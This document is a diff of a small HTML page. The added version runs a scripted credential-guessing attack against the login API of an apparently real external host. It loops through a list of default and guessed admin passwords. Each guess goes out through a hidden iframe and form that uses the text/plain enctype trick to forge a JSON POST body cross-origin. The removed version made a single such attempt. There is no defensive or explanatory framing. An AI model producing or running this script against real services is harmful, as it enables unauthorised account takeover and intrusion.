@@ -1,11 +1,22 @@
-<!doctype html><meta charset=utf-8><title>q3</title>
-<body>
-<iframe name="f" id="f" style="width:600px;height:200px"></iframe>
-<form id="lf" method="POST" target="f" enctype="text/plain" action="https://anti.hotkey.top/api/auth/login" accept-charset="utf-8">
-<textarea name='{"username":"admin","password":"admin123","x":"'>"}</textarea>
-</form>
+<!doctype html><meta charset=utf-8><title>q4</title><body>
 <script>
-f.addEventListener('load',()=>{document.title='loaded '+Date.now()});
-lf.submit();
-setTimeout(()=>{document.title='done '+Date.now();},4000);
+const C=[["admin","admin"],["admin","123456"],["admin","admin888"],["admin","admin123456"],["admin","admin1234"],["admin","admin@123"],["admin","Admin@123"],["admin","12345678"],["admin","password"],["admin","muxla123"],["admin","agy123"],["admin","antimuxla"],["root","admin123"],["administrator","admin123"]];
+let i=0;
+function next(){
+  if(i>=C.length){document.title='done '+Date.now();return;}
+  const j=i++; const u=C[j][0], p=C[j][1];
+  const nm='f'+j;
+  const fr=document.createElement('iframe'); fr.name=nm; fr.id=nm; fr.style.display='none';
+  document.body.appendChild(fr);
+  const f=document.createElement('form');
+  f.method='POST'; f.target=nm; f.enctype='text/plain'; f.action='https://anti.hotkey.top/api/auth/login';
+  const ta=document.createElement('textarea');
+  ta.name='{"username":"'+u+'","password":"'+p+'","x":"';
+  ta.value='"}';
+  f.appendChild(ta); document.body.appendChild(f);
+  document.title='try '+j+' '+u+'/'+p;
+  f.submit();
+  setTimeout(next, 950);
+}
+setTimeout(next, 200);
 </script>
